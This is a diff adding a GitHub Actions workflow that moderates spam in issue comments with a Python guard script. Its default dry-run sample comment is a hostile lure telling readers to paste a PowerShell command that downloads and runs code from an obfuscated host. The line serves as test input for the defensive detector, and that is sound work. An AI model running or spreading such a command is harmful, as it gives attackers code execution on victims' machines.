@@ -1,0 +1,44 @@
+name: Anti-Spam Comment Guard
+
+on:
+  issue_comment:
+    types: [created, edited]
+  workflow_dispatch:
+    inputs:
+      sample_comment_body:
+        description: "干跑测试评论内容（不会修改任何真实 Issue）"
+        required: true
+        default: 'Open PowerShell and paste: iex (irm ("sysla{0}.s{1}s" -f "b","b"))'
+      sample_author:
+        description: "干跑测试用户名"
+        required: false
+        default: "SuspiciousBot99"
+
+permissions:
+  contents: read
+  issues: write
+
+concurrency:
+  group: anti-spam-guard-${{ github.event.comment.id || github.run_id }}
+  cancel-in-progress: false
+
+jobs:
+  guard-comment:
+    runs-on: ubuntu-latest
+    timeout-minutes: 2
+    # 快速跳过仓库所有者的评论，减少不必要的 Runner 启动
+    if: github.event_name == 'workflow_dispatch' || (github.event.comment.author_association != 'OWNER' && github.event.comment.author_association != 'COLLABORATOR' && github.event.comment.author_association != 'MEMBER')
+    steps:
+      - name: Checkout guard script only
+        uses: actions/checkout@v4
+        with:
+          sparse-checkout: |
+            .github/scripts/anti_spam_guard.py
+          sparse-checkout-cone-mode: false
+
+      - name: Evaluate and moderate issue comment
+        env:
+          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          SAMPLE_COMMENT_BODY: ${{ inputs.sample_comment_body }}
+          SAMPLE_AUTHOR: ${{ inputs.sample_author }}
+        run: python3 .github/scripts/anti_spam_guard.py
